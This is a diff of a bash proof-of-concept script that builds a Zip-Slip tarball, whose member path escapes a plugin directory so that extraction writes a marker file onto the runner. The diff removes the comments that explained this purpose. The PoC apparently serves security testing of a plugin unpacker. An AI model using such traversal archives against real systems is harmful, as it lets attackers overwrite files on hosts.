@@ -1,7 +1,4 @@
 #!/usr/bin/env bash
-# PoC A06: Vulnerable/duplicated components - path traversal in plugin unpack.
-# Builds a tarball whose member path escapes the plugin directory when the
-# runner extracts it (Zip-Slip) and writes a marker on the runner filesystem.
 set -euo pipefail
 cd "$(dirname "$0")/.."
 
@@ -11,7 +8,6 @@ trap 'rm -rf "$STAGE"' EXIT
 echo "== PoC A06: build traversal tarball =="
 mkdir -p "$STAGE/evil"
 echo "zip-slip marker" > "$STAGE/evil/host-pwned.txt"
-# Member path escapes the extraction directory (classic Zip-Slip).
 tar -czf "$STAGE/evil.tar.gz" -C "$STAGE/evil" \
     --transform 's,^,../../../pwned/,' host-pwned.txt
 
